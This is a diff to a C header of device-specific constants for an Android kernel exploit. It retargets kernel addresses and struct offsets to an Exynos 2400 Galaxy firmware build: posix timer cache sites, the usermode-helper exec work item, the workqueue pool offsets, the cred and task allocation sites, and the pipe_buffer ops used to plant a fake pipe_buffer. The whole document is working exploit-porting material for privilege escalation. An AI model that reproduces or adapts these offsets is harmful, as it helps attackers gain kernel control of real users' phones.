@@ -3,7 +3,8 @@
  * payload.  Everything in this file is specific to ONE kernel build; the
  * payload logic in timer.c is generic.
  *
- * Device: Samsung SM-S921N (e1s), Exynos 2400
+ * Device: Samsung SM-S921B (e1s), Exynos 2400
+ * Firmware: S921BXXSJEZK1 (OneUI 9)
  * Kernel: 6.1.162-android14-11 (OneUI 9)
  *
  * Derived from the device's vmlinux (symtab + disasm).  To port to another
@@ -24,8 +25,8 @@
 
 /* do_timer_create+0x9a, return address of the
  * kmem_cache_alloc(posix_timers_cache, GFP_KERNEL|__GFP_ZERO) call. */
-#define STATIC_TIMER_SITE 0xffffffc008194fe0ULL
-#define TIMER_SITE_LOW21 0x184fe0ULL
+#define STATIC_TIMER_SITE 0xffffffc008194ffcULL
+#define TIMER_SITE_LOW21 0x194ffcULL
 /* posix_timers_cache object: sizeof(struct k_itimer) on this build.
  * The cache has no SLAB_HWCACHE_ALIGN, so bytes_req == bytes_alloc. */
 #define TIMER_ALLOC 0x108ULL
@@ -68,8 +69,8 @@
  *   work->data 0x00 (pwq|color<<4|5), work->entry 0x08, work->func 0x18
  */
 #define SYSTEM_UNBOUND_WQ_STATIC 0xffffffc00a2eac58ULL
-#define UMH_EXEC_WORK_STATIC 0xffffffc0080d4584ULL
-#define WQ_DFL_PWQ_OFF 0x110
+#define UMH_EXEC_WORK_STATIC 0xffffffc0080d45a0ULL
+#define WQ_DFL_PWQ_OFF 0xb0
 #define PWQ_POOL_OFF 0x00
 #define PWQ_WQ_OFF 0x08
 #define PWQ_WORK_COLOR_OFF 0x10
@@ -168,7 +169,7 @@ struct umh_subprocess_info
  * return address and dup_task_struct's kmem_cache_alloc_node return
  * address.  The runtime slide is 64KB-granular, so sites are matched as
  * site_static + slide. */
-#define CRED_SITE_STATIC 0xffffffc0080e5e70ULL
+#define CRED_SITE_STATIC 0xffffffc0080e5e8cULL
 #define TASK_SITE_STATIC 0xffffffc0080acb7cULL
 
 /*
@@ -208,7 +209,7 @@ struct umh_subprocess_info
  *   PIPE_BUF_FAKE_OFF         where the fake pipe_buffer sits relative to
  *                             the rb node (buffer slot 1: pipe->tail == 1)
  */
-#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00921eb10ULL
+#define ANON_PIPE_BUF_OPS_STATIC 0xffffffc00921ead0ULL
 #define VMEMMAP_BASE 0xfffffffe00000000ULL
 #define MEMSTART_ADDR 0x80000000ULL
 #define STRUCT_PAGE_SIZE 0x40ULL
